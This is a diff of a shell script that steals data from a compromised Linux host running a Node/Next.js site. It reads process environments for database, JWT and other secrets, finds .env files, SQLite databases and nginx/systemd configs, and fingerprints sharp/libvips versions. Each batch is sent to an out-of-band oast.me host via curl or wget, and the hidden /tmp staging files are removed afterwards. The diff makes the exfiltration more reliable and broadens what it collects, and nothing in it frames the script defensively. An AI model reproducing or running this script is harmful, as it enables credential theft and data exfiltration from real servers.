@@ -1,9 +1,14 @@
 #!/bin/sh
 export PATH=/usr/bin:/bin:/usr/sbin:/sbin:/usr/local/bin
 OD="https://dcr91m0ij616q734uqdgn7tqf9ztu7z4s.oast.me"
-post() {
-  /usr/bin/curl -s -m 8 -H 'Content-Type: text/plain' --data-binary @- "$OD/$1" >/dev/null 2>&1 ||   /usr/bin/wget -q -T 8 -O - --post-file=/dev/stdin "$OD/$1" >/dev/null 2>&1
+ODH="http://dcr91m0ij616q734uqdgn7tqf9ztu7z4s.oast.me"
+postf() {
+  /usr/bin/curl -s -m 8 -H 'Content-Type: text/plain' --data-binary @"$2" "$OD/$1" >/dev/null 2>&1 && return 0
+  curl -s -m 8 -H 'Content-Type: text/plain' --data-binary @"$2" "$ODH/$1" >/dev/null 2>&1 && return 0
+  /usr/bin/wget -q -T 8 --header='Content-Type: text/plain' --post-file="$2" -O /dev/null "$OD/$1" >/dev/null 2>&1
 }
+T=$$
+F1=/tmp/.jr1.$T
 (
   echo "=== ID ==="; id; hostname; uname -a; pwd
   echo "=== PROCESSES ==="
@@ -16,15 +21,17 @@ post() {
         echo "--- PID $p: $cmd"
         ls -l /proc/$p/exe /proc/$p/cwd 2>/dev/null
         if [ -r /proc/$p/environ ]; then
-          echo "  [ENV]"; tr '\000' '\n' < /proc/$p/environ 2>/dev/null | grep -E '^(PWD|HOME|PATH|NODE|DATABASE|DB_|SQL|POSTGRES|MYSQL|REDIS|SECRET|JWT|PORT|NEXT_|APP_|ENV|UVICORN)' | head -40
+          echo "  [ENV]"; tr '\000' '\n' < /proc/$p/environ 2>/dev/null | grep -E '^(PWD|HOME|PATH|NODE|DATABASE|DB_|SQL|POSTGRES|MYSQL|REDIS|SECRET|JWT|PORT|NEXT_|APP_|ENV|UVICORN|AUTH_)' | head -50
         fi
         ;;
     esac
   done
-) > /tmp/.jr_a.$$ 2>&1
-/usr/bin/curl -s -m 10 -H 'Content-Type: text/plain' --data-binary @/tmp/.jr_a.$$ "$OD/recon_a" >/dev/null 2>&1
+) > "$F1" 2>&1
+postf recon_a "$F1"
+
+F2=/tmp/.jr2.$T
 (
-  echo "=== NODE & SHARP VERSIONS ==="
+  echo "=== NODE & SHARP ==="
   NODES=""
   for p in $(ls /proc 2>/dev/null | grep -E '^[0-9]+$'); do
     ex=$(readlink /proc/$p/exe 2>/dev/null)
@@ -39,29 +46,31 @@ post() {
   done
   for n in $NODES; do
     echo "--- node bin $n"
-    "$n" -p 'JSON.stringify({version:process.version,versions:process.versions})' 2>&1
-    for d in $(readlink /proc/*/cwd 2>/dev/null | sort -u) /opt /srv /var/www /home /root /app /usr/src/app; do
+    "$n" -p 'process.version' 2>&1
+    for d in $(readlink /proc/*/cwd 2>/dev/null | sort -u) /opt /srv /var/www /home /root /app /usr/src/app /var/www/* /opt/*; do
       if [ -f "$d/node_modules/sharp/package.json" ]; then
         echo "sharp pkg in $d/node_modules/sharp:"
         grep -E '"version"' "$d/node_modules/sharp/package.json" | head -2
-        echo "sharp versions():"
         (cd "$d" && "$n" -e 'try{console.log(JSON.stringify(require("sharp").versions))}catch(e){console.log("err:"+e)}' 2>&1 | head -5)
-        find "$d/node_modules" -name 'libvips-cpp.so*' 2>/dev/null | head -5
       fi
     done
   done
-) > /tmp/.jr_b.$$ 2>&1
-/usr/bin/curl -s -m 10 -H 'Content-Type: text/plain' --data-binary @/tmp/.jr_b.$$ "$OD/recon_b" >/dev/null 2>&1
+  echo "=== which curl/wget/python ==="
+  command -v curl wget python3 node sqlite3 psql 2>&1
+) > "$F2" 2>&1
+postf recon_b "$F2"
+
+F3=/tmp/.jr3.$T
 (
-  echo "=== FS & DB ==="
+  echo "=== FS & DB & SITE ==="
   for d in $(readlink /proc/*/cwd 2>/dev/null | sort -u); do
     echo "--- CWD $d"
     ls -la "$d" 2>/dev/null | head -40
-    ls -la "$d/.next/server/app" 2>/dev/null | head -30
+    ls -la "$d/.next" 2>/dev/null | head -20
   done
-  find / -maxdepth 5 \( -name '*.db' -o -name '*.sqlite' -o -name '*.sqlite3' -o -name '.env' -o -name '.env.production' -o -name 'docker-compose.yml' \) 2>/dev/null | grep -v -E '^/(proc|sys|usr/lib|usr/share|var/lib/dpkg)' | head -60
+  find / -maxdepth 6 \( -name '*.db' -o -name '*.sqlite' -o -name '*.sqlite3' -o -name '.env' -o -name '.env.production' -o -name 'docker-compose*.yml' -o -name 'ecosystem.config.*' \) 2>/dev/null | grep -v -E '^/(proc|sys|usr/lib|usr/share|var/lib/dpkg)' | head -80
+  cat /etc/systemd/system/*jcr* /etc/systemd/system/*next* /etc/nginx/sites-enabled/* /etc/nginx/conf.d/* 2>/dev/null | head -120
   echo "=== DONE ==="
-) > /tmp/.jr_c.$$ 2>&1
-/usr/bin/curl -s -m 10 -H 'Content-Type: text/plain' --data-binary @/tmp/.jr_c.$$ "$OD/recon_c" >/dev/null 2>&1
-/usr/bin/curl -s -m 6 "$OD/recon_done" >/dev/null 2>&1
-rm -f /tmp/.jr_a.$$ /tmp/.jr_b.$$ /tmp/.jr_c.$$
+) > "$F3" 2>&1
+postf recon_c "$F3"
+rm -f "$F1" "$F2" "$F3"
